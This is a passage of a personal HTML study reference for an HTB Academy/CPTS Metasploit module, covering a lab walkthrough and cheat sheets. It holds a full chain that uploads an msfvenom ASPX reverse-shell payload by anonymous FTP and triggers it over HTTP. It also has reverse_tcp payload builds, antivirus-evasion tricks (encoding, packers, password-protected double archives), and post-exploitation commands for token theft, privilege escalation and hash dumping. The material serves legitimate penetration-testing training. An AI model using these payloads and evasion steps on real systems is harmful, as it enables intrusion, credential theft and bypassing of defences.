+<div class="sim">
+<div class="simtitle">Anonymous FTP Write → Web-Triggered Reverse Shell</div>
+<div class="simsub">FTP :21 (anonymous) shares webroot with HTTP :80</div>
+<table class="lane">
+<tr><th>t</th><th>ATTACKER</th><th>TARGET</th></tr>
+<tr><td>t0</td><td><code class="inline">nmap -sV -p- 10.10.10.5</code> → 21/ftp + 80/http (IIS 7.5)</td><td>—</td></tr>
+<tr><td>t1</td><td><code class="inline">ftp 10.10.10.5</code> → login <code class="inline">anonymous</code> → sees <code class="inline">aspnet_client/</code></td><td>.aspx payloads will execute here</td></tr>
+<tr><td>t2</td><td><code class="inline">msfvenom -p windows/meterpreter/reverse_tcp LHOST=.. LPORT=1337 -f aspx &gt; reverse_shell.aspx</code></td><td>—</td></tr>
+<tr><td>t3</td><td><code class="inline">ftp&gt; put reverse_shell.aspx</code></td><td><b class="tag">TARGET</b> webroot now serves the payload over HTTP</td></tr>
+<tr><td>t4</td><td><code class="inline">use multi/handler</code> → <code class="inline">set LHOST/LPORT</code> → <code class="inline">run</code> (listener up first!)</td><td>—</td></tr>
+<tr><td>t5</td><td>Browse to <code class="inline">http://10.10.10.5/reverse_shell.aspx</code></td><td><b class="tag2">TARGET</b> executes the payload server-side — blank page, no visual sign</td></tr>
+</table>
+<div class="callout verdict">VERDICT: Meterpreter lands as <b>IIS APPPOOL\Web</b>. Session died shortly after (unencoded stageless payload) — a reminder that encoding a fragile payload buys stability, not just evasion.</div>
+</div>
+<div class="callout warn">Start the <code class="inline">multi/handler</code> listener <b>before</b> triggering the payload — order matters, the target dials out and needs somewhere to land.</div>
+
+<!-- ================= 12 ================= -->
+<h2 class="section" id="s12"><span class="num">12</span><span class="title">MSFVenom Cheat Sheet</span></h2>
+<p>MSFVenom replaced the old <code class="inline">msfpayload | msfencode</code> pipeline (pre-2015) — one tool for payload generation <i>and</i> encoding.</p>
+
+<div class="code-label">Anatomy of an msfvenom command</div>
+<pre>msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=1337 -f aspx -o reverse_shell.aspx</pre>
+<table>
+<tr><th>Flag</th><th>Meaning</th></tr>
+<tr><td><code class="inline">-p</code></td><td>Payload path to build.</td></tr>
+<tr><td><code class="inline">-a</code> / <code class="inline">--platform</code></td><td>Target architecture / platform (usually auto-detected from <code class="inline">-p</code>).</td></tr>
+<tr><td><code class="inline">LHOST</code> / <code class="inline">LPORT</code></td><td>Callback address the executed payload dials.</td></tr>
+<tr><td><code class="inline">-e</code></td><td>Encoder to apply (e.g. <code class="inline">x86/shikata_ga_nai</code>).</td></tr>
+<tr><td><code class="inline">-i</code></td><td>Encoding iterations.</td></tr>
+<tr><td><code class="inline">-b</code></td><td>Bad characters to avoid (e.g. <code class="inline">"\x00"</code>) — breaks buffer parsing if left in.</td></tr>
+<tr><td><code class="inline">-f</code></td><td>Output format: <code class="inline">exe elf aspx php raw perl war ...</code></td></tr>
+<tr><td><code class="inline">-o</code> / <code class="inline">&gt; file</code></td><td>Output filename — pick something innocuous a user might open.</td></tr>
+<tr><td><code class="inline">-l payloads</code></td><td>List every available payload.</td></tr>
+</table>
+
+<h3>Quick reference builds</h3>
+<pre>waell@htb[/htb]$ msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=1337 -f aspx &gt; reverse_shell.aspx
+waell@htb[/htb]$ msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=8080 -e x86/shikata_ga_nai -f exe -o payload.exe
+waell@htb[/htb]$ msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b "\x00" -f perl -e x86/shikata_ga_nai</pre>
+
+<div class="callout info">Encoding once ≠ evasion. A single-pass SGN executable in this module's own VirusTotal test still hit <b>52/65</b> engines — encoding today mainly fixes bad-character/stability issues, not detection.</div>
+
+<!-- ================= 13 ================= -->
+<h2 class="section" id="s13"><span class="num">13</span><span class="title">AV Evasion &amp; Detection Testing</span></h2>
+<h3>Checking detection before delivery</h3>
+<pre>waell@htb[/htb]$ msf-virustotal -k &lt;API key&gt; -f payload.exe
+<span class="out">[*] Analysis Report: payload (52 / 65 engines flagged)</span></pre>
+<div class="callout bad">Uploading to a public multi-scanner shares your sample's hash with every AV vendor behind it. Never do this on a live-engagement payload against public VirusTotal — use it for learning/testing generic payloads only.</div>
+
+<h3>Packers</h3>
+<p>A packer compresses the payload together with its decompression stub into one executable; at runtime the stub restores the original binary in memory, adding a layer against static file scanning.</p>
+<div class="pill">UPX</div><div class="pill">The Enigma Protector</div><div class="pill">MPRESS</div><div class="pill">Themida</div><div class="pill">Morphine</div>
+
+<h3>The "double-archive" evasion trick</h3>
+<pre>waell@htb[/htb]$ rar a ~/test.rar -p ~/payload.js       <span class="c1"># password-protect, archive #1</span>
+waell@htb[/htb]$ mv test.rar test                        <span class="c1"># strip the .rar extension</span>
+waell@htb[/htb]$ rar a test2.rar -p test                  <span class="c1"># password-protect, archive #2</span>
+waell@htb[/htb]$ mv test2.rar test2                       <span class="c1"># strip the extension again</span></pre>
+<div class="callout tip">Password-protected archives block AV engines from statically scanning inside them — double-wrapping + extension-stripping defeats both content and extension-based filters at once.</div>
+
+<h3>Exploit coding hygiene (porting/writing your own)</h3>
+<table>
+<tr><th>Technique</th><th>Why</th></tr>
+<tr><td>Randomize the <code class="inline">Offset</code> in <code class="inline">'Targets'</code></td><td>Breaks IDS/IPS signature matches built on well-known exploit buffer patterns.</td></tr>
+<tr><td>Avoid obvious NOP sleds</td><td>NOP sleds (where shellcode lands post-overflow) are a classic IDS/IPS signature target.</td></tr>
+<tr><td>Test in a sandbox first</td><td>You may only get one shot on the real target — validate the exploit crashes/lands cleanly beforehand.</td></tr>
+<tr><td>Strip author comments / ASCII art</td><td>Public tool source often carries recognizable strings that become easy AV/EDR signatures.</td></tr>
+</table>
+
+<h3>MSF6 hardening (August 2020 update, still current baseline)</h3>
+<ul>
+  <li>End-to-end <b>AES encryption</b> across all Meterpreter implementations (Windows, Python, Java, Mettle, PHP).</li>
+  <li><b>SMBv3</b> client + encryption support.</li>
+  <li>Polymorphic Windows shellcode generation — instructions shuffled per build instead of a static routine.</li>
+  <li>Windows Meterpreter DLLs resolve functions by <b>ordinal</b> instead of by name; the <code class="inline">ReflectiveLoader</code> export string is no longer present as plain text.</li>
+  <li>Mimikatz extension retired → <b>Kiwi</b> is the maintained successor.</li>
+</ul>
+<div class="callout warn">MSF5-generated payloads and MSF5 sessions are incompatible with MSF6 — a mixed-version handler/payload pair simply won't talk to each other.</div>
+
+<!-- ================= 14 ================= -->
+<h2 class="section" id="s14"><span class="num">14</span><span class="title">Porting &amp; Writing Modules</span></h2>
+<p>When no existing module fits, port an ExploitDB PoC in, or write one from scratch. Search <code class="inline">searchsploit &lt;keyword&gt;</code> for candidates already tagged "(Metasploit)".</p>
+<div class="code-label">Ported module skeleton</div>
+<pre>class MetasploitModule &lt; Msf::Exploit::Remote
+  Rank = ExcellentRanking
+  include Msf::Exploit::Remote::HttpClient
+  include Msf::Exploit::PhpEXE
+  include Msf::Auxiliary::Report
+
+  def initialize(info={})
+    super(update_info(info,
+      'Name'    =&gt; "...",
+      'References' =&gt; [['CVE','2019-xxxx']],
+      'Targets' =&gt; [[ 'Target vX', {} ]],
+      'DisclosureDate' =&gt; "YYYY-MM-DD"))
+  end
+  register_options([ OptString.new('TARGETURI', [true,'Base path','/']) ])
+end</pre>
+<table>
+<tr><th>Mixin</th><th>Purpose</th></tr>
+<tr><td><code class="inline">Msf::Exploit::Remote::HttpClient</code></td><td>Methods for acting as an HTTP client against the target service.</td></tr>
+<tr><td><code class="inline">Msf::Exploit::PhpEXE</code></td><td>Generates a first-stage PHP payload.</td></tr>
+<tr><td><code class="inline">Msf::Exploit::FileDropper</code></td><td>Transfers files and auto-cleans them after the session ends.</td></tr>
+<tr><td><code class="inline">Msf::Auxiliary::Report</code></td><td>Reports discovered data back into the MSF database.</td></tr>
+</table>
+<div class="callout tip">Drop new modules into the matching subfolder under <code class="inline">/usr/share/metasploit-framework/modules/exploits/&lt;platform&gt;/&lt;service&gt;/</code> — msfconsole picks them up on the next <code class="inline">search</code> without a restart.</div>
+
+<!-- ================= 15 — MASTER CHEAT SHEET ================= -->
+<h2 class="section" id="s15"><span class="num">15</span><span class="title">Master Cheat Sheet</span></h2>
+<table>
+<tr><th>What you want</th><th>Command</th></tr>
+<tr><td>Launch console (quiet)</td><td><code class="inline">msfconsole -q</code></td></tr>
+<tr><td>Search modules</td><td><code class="inline">search &lt;keyword&gt;</code></td></tr>
+<tr><td>Select a module</td><td><code class="inline">use &lt;#|path&gt;</code></td></tr>
+<tr><td>Read module info</td><td><code class="inline">info</code></td></tr>
+<tr><td>Show/set options</td><td><code class="inline">options</code> / <code class="inline">set OPT val</code> / <code class="inline">setg OPT val</code></td></tr>
+<tr><td>Pick a target</td><td><code class="inline">show targets</code> / <code class="inline">set target &lt;#&gt;</code></td></tr>
+<tr><td>Pick a payload</td><td><code class="inline">show payloads</code> / <code class="inline">set payload &lt;#|path&gt;</code></td></tr>
+<tr><td>Filter output</td><td><code class="inline">grep &lt;str&gt; &lt;cmd&gt;</code></td></tr>
+<tr><td>Fire the exploit</td><td><code class="inline">run</code> / <code class="inline">exploit</code> / <code class="inline">exploit -j</code> (background)</td></tr>
+<tr><td>List / interact with sessions</td><td><code class="inline">sessions -l</code> / <code class="inline">sessions -i &lt;#&gt;</code></td></tr>
+<tr><td>List / kill jobs</td><td><code class="inline">jobs -l</code> / <code class="inline">kill &lt;#&gt;</code> / <code class="inline">jobs -K</code></td></tr>
+<tr><td>Init database</td><td><code class="inline">sudo msfdb init</code></td></tr>
+<tr><td>Nmap inside msfconsole</td><td><code class="inline">db_nmap -sV -sS &lt;target&gt;</code></td></tr>
+<tr><td>Import/export scans</td><td><code class="inline">db_import file.xml</code> / <code class="inline">db_export -f xml out.xml</code></td></tr>
+<tr><td>View hosts / services / creds / loot</td><td><code class="inline">hosts</code> / <code class="inline">services</code> / <code class="inline">creds</code> / <code class="inline">loot</code></td></tr>
+<tr><td>Switch workspace</td><td><code class="inline">workspace -a &lt;name&gt;</code> / <code class="inline">workspace &lt;name&gt;</code></td></tr>
+<tr><td>Load a plugin</td><td><code class="inline">load &lt;plugin&gt;</code></td></tr>
+<tr><td>Get current user (Meterpreter)</td><td><code class="inline">getuid</code></td></tr>
+<tr><td>Drop to native shell</td><td><code class="inline">shell</code></td></tr>
+<tr><td>Migrate process</td><td><code class="inline">migrate &lt;PID&gt;</code></td></tr>
+<tr><td>Steal a token</td><td><code class="inline">steal_token &lt;PID&gt;</code></td></tr>
+<tr><td>Elevate privileges</td><td><code class="inline">getsystem</code></td></tr>
+<tr><td>Dump hashes</td><td><code class="inline">hashdump</code> / <code class="inline">lsa_dump_sam</code> / <code class="inline">lsa_dump_secrets</code></td></tr>
+<tr><td>Suggest local privescs</td><td><code class="inline">use post/multi/recon/local_exploit_suggester</code></td></tr>
+<tr><td>Build a payload</td><td><code class="inline">msfvenom -p &lt;payload&gt; LHOST=&lt;ip&gt; LPORT=&lt;port&gt; -f &lt;fmt&gt; -o out</code></td></tr>
+<tr><td>Encode a payload</td><td><code class="inline">msfvenom ... -e x86/shikata_ga_nai -i &lt;iterations&gt; -b "\x00"</code></td></tr>
+<tr><td>List all msfvenom payloads</td><td><code class="inline">msfvenom -l payloads</code></td></tr>
+<tr><td>Set up a catcher for any payload</td><td><code class="inline">use multi/handler</code> → <code class="inline">set LHOST/LPORT</code> → <code class="inline">run</code></td></tr>
+<tr><td>Search ExploitDB from CLI</td><td><code class="inline">searchsploit &lt;keyword&gt;</code></td></tr>
+</table>
+
+<!-- ================= 16 — DECISION TREE ================= -->
+<h2 class="section" id="s16"><span class="num">16</span><span class="title">Decision Tree</span></h2>
+<table>
+<tr><th>Situation</th><th>Pick</th></tr>
+<tr><td>Known CVE, module already exists</td><td><code class="inline">search</code> → <code class="inline">use</code> → <code class="inline">options</code> → <code class="inline">run</code>, straight through msfconsole</td></tr>
+<tr><td>No listed exploit fits, but a PoC exists on ExploitDB</td><td><code class="inline">searchsploit</code>, port the script in as a module (§14)</td></tr>
+<tr><td>Need a standalone file to deliver via upload/email/USB</td><td><code class="inline">msfvenom</code> to the matching format, catch with <code class="inline">multi/handler</code></td></tr>
+<tr><td>Landed low-priv shell, unsure of the escalation path</td><td><code class="inline">post/multi/recon/local_exploit_suggester</code></td></tr>
+<tr><td>Landed in one service account, need a different one</td><td><code class="inline">ps</code> → <code class="inline">steal_token &lt;PID&gt;</code></td></tr>
+<tr><td>Payload keeps dying / unstable</td><td>Encode it (<code class="inline">-e x86/shikata_ga_nai</code>) or switch to a stageless variant</td></tr>
+<tr><td>Payload flagged by AV in testing</td><td>Encode → pack → double-archive+password — remember none of this beats modern EDR alone</td></tr>
+<tr><td>Multiple hosts / a real engagement</td><td>Set up the database + a workspace first, everything else keeps itself organized from there</td></tr>
+</table>
+<div class="callout tip">Print/pin the master cheat sheet above and keep the simulation boxes in mind whenever a module stalls — think about whether it's a target-side control (patched/hardened), a network control (firewall/AV), or a payload-stability issue before reaching for a bigger hammer.</div>
+
+<footer>
+CPTS · Module 06 — Metasploit &amp; MSFvenom · Personal study reference, compiled from HTB Academy course material
+</footer>
+
+</div>
+</body>
+</html>
